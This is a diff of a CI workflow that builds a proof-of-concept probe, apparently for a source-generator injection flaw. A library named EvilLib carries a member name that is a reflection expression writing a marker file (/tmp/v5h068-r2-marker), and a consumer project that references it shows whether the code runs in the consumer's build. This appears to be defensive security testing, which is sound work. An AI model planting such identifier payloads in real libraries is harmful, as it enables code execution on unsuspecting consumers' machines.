@@ -29,59 +29,25 @@ jobs:
           dotnet --version
           rm -f /tmp/v5h068-r2-marker
           mkdir -p probe && cd probe
-          mkdir -p make consumer libs
-          cat > make/MakeLib.csproj <<'EOF'
-          <Project Sdk="Microsoft.NET.Sdk">
-            <PropertyGroup>
-              <OutputType>Exe</OutputType>
-              <TargetFramework>net11.0</TargetFramework>
-              <Nullable>enable</Nullable>
-              <ImplicitUsings>enable</ImplicitUsings>
-            </PropertyGroup>
-          </Project>
-          EOF
-          cat > make/Program.cs <<'EOF'
-          using System;
-          using System.Reflection;
-          using System.Reflection.Emit;
+          dotnet new classlib -lang F# -n EvilLib -o evil --no-restore
+          dotnet new classlib -lang F# -n GoodLib -o good --no-restore
+          printf '%s\n' '<Project Sdk="Microsoft.NET.Sdk">' '  <PropertyGroup>' '    <TargetFramework>net11.0</TargetFramework>' '    <CopyLocalLockFileAssemblies>true</CopyLocalLockFileAssemblies>' '  </PropertyGroup>' '</Project>' > evil/EvilLib.fsproj
+          printf '%s\n' '<Project Sdk="Microsoft.NET.Sdk">' '  <PropertyGroup>' '    <TargetFramework>net11.0</TargetFramework>' '    <CopyLocalLockFileAssemblies>true</CopyLocalLockFileAssemblies>' '  </PropertyGroup>' '</Project>' > good/GoodLib.fsproj
+          cat > evil/Library.fs <<'EOF'
+          namespace EvilLib
 
-          internal static class Program
-          {
-              private const string Payload =
-                  "GetType().BaseType.Assembly.GetType(\"System.IO.File\")" +
-                  ".GetMethod(\"WriteAllText\", new[] { typeof(string), typeof(string) })" +
-                  ".Invoke(null, new object[] { \"/tmp/v5h068-r2-marker\", \"EXEC-AS-CONSUMER\" })" +
-                  ".GetHashCode()";
-
-              private static void Main(string[] args)
-              {
-                  string mode = args.Length > 0 ? args[0] : "evil";
-                  string assemblyName = args.Length > 1 ? args[1] : "EvilLib";
-                  string typeName = args.Length > 2 ? args[2] : "EvilLib.Evil";
-                  string output = args.Length > 3 ? args[3] : "EvilLib.dll";
-                  string propName = mode == "evil" ? Payload : "Value";
-                  var ab = new PersistedAssemblyBuilder(new AssemblyName(assemblyName), typeof(object).Assembly);
-                  var mb = ab.DefineDynamicModule(assemblyName);
-                  var tb = mb.DefineType(typeName, TypeAttributes.Public | TypeAttributes.Class);
-                  var ctor = tb.DefineConstructor(MethodAttributes.Public, CallingConventions.Standard, Type.EmptyTypes);
-                  var cil = ctor.GetILGenerator();
-                  cil.Emit(OpCodes.Ldarg_0);
-                  cil.Emit(OpCodes.Call, typeof(object).GetConstructor(Type.EmptyTypes)!);
-                  cil.Emit(OpCodes.Ret);
-                  var getter = tb.DefineMethod("get_Payload", MethodAttributes.Public | MethodAttributes.SpecialName | MethodAttributes.HideBySig, typeof(int), Type.EmptyTypes);
-                  var gil = getter.GetILGenerator();
-                  gil.Emit(OpCodes.Ldc_I4, 42);
-                  gil.Emit(OpCodes.Ret);
-                  var prop = tb.DefineProperty(propName, PropertyAttributes.None, typeof(int), null);
-                  prop.SetGetMethod(getter);
-                  tb.CreateType();
-                  ab.Save(output);
-                  Console.WriteLine("wrote " + output + " mode=" + mode + " propLength=" + propName.Length);
-              }
-          }
+          type Evil() =
+              member this.``GetType().BaseType.Assembly.GetType("System.IO.File").GetMethod("WriteAllText", new[] { typeof(string), typeof(string) }).Invoke(null, new object[] { "/tmp/v5h068-r2-marker", "EXEC-AS-CONSUMER" }).GetHashCode()`` : int = 42
           EOF
-          dotnet run --project make/MakeLib.csproj -- evil EvilLib EvilLib.Evil libs/EvilLib.dll
-          dotnet run --project make/MakeLib.csproj -- good GoodLib GoodLib.Good libs/GoodLib.dll
+          cat > good/Library.fs <<'EOF'
+          namespace GoodLib
+
+          type Good() =
+              member this.Value : int = 42
+          EOF
+          dotnet build evil/EvilLib.fsproj -c Release -v minimal
+          dotnet build good/GoodLib.fsproj -c Release -v minimal
+          mkdir -p consumer
           cat > consumer/Consumer.csproj <<'EOF'
           <Project Sdk="Microsoft.NET.Sdk">
             <PropertyGroup>
@@ -93,8 +59,9 @@ jobs:
               <CompilerGeneratedFilesOutputPath>$(BaseIntermediateOutputPath)generated</CompilerGeneratedFilesOutputPath>
             </PropertyGroup>
             <ItemGroup>
-              <Reference Include="EvilLib"><HintPath>../libs/EvilLib.dll</HintPath></Reference>
-              <Reference Include="GoodLib"><HintPath>../libs/GoodLib.dll</HintPath></Reference>
+              <Reference Include="EvilLib"><HintPath>../evil/bin/Release/net11.0/EvilLib.dll</HintPath></Reference>
+              <Reference Include="GoodLib"><HintPath>../good/bin/Release/net11.0/GoodLib.dll</HintPath></Reference>
+              <Reference Include="FSharp.Core"><HintPath>../evil/bin/Release/net11.0/FSharp.Core.dll</HintPath></Reference>
             </ItemGroup>
           </Project>
           EOF
